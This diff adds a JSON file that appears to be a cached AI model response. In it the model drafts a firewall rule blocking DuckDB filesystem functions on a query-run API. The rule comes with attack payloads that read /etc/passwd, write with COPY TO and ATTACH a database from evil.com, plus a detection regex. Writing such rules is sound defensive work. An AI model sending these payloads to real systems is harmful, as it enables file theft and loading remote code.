@@ -1,0 +1,109 @@
+{
+ "request_sha256": "503bd827a037a77c7b174ca6a166bacea9a4089155aed17ecb4479a0cbbcf66e",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_rule_draft",
+        "args": {
+         "rule": {
+          "methods": [
+           "GET",
+           "POST",
+           "PUT",
+           "PATCH",
+           "DELETE"
+          ],
+          "path": "/runs",
+          "rationale": "Block unauthenticated SQL execution exploiting DuckDB filesystem primitives (read_csv, copy to, attach, etc.) via query run API.",
+          "more_paths": [
+           "/checks"
+          ],
+          "conditions": [
+           {
+            "value": "\\b(read_(csv|parquet|json|text|blob)|copy[\\s\\S]*?to\\b|glob\\s*\\(|attach\\b|load\\b|install\\b|httpfs)\\b",
+            "transforms": [
+             "lowercase",
+             "urlDecodeUni"
+            ],
+            "target": "REQUEST_BODY",
+            "operator": "rx"
+           }
+          ],
+          "path_match": "route"
+         },
+         "attack_examples": [
+          {
+           "body": "{\"type\": \"query\", \"params\": {\"sql\": \"SELECT * FROM read_csv('/etc/passwd')\"}}",
+           "method": "POST",
+           "target": "/runs",
+           "content_type": "application/json"
+          },
+          {
+           "body": "{\"type\": \"query\", \"params\": {\"sql\": \"COPY (SELECT 1)\\nTO '/tmp/out.txt'\"}}",
+           "method": "POST",
+           "target": "/runs",
+           "content_type": "application/json"
+          },
+          {
+           "body": "{\"type\": \"query\", \"params\": {\"sql\": \"ATTACH 'http://evil.com/db.duckdb' AS evil\"}}",
+           "method": "POST",
+           "target": "/runs",
+           "content_type": "application/json"
+          }
+         ],
+         "benign_examples": [
+          {
+           "content_type": "application/json",
+           "method": "POST",
+           "target": "/runs",
+           "body": "{\"type\": \"query\", \"params\": {\"sql\": \"SELECT * FROM orders WHERE amount > 100\"}}"
+          },
+          {
+           "method": "POST",
+           "target": "/runs",
+           "content_type": "application/json",
+           "body": "{\"type\": \"query_diff\", \"params\": {\"model\": \"my_model\"}}"
+          }
+         ]
+        },
+        "id": "call_1144391907613170117"
+       },
+       "thoughtSignature": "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"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 16988,
+   "candidatesTokenCount": 453,
+   "totalTokenCount": 18083,
+   "cachedContentTokenCount": 12305,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 16988
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 12305
+    }
+   ],
+   "thoughtsTokenCount": 642,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "BR8Pa5quNPO7kdUPq6HmoAg"
+ }
+}
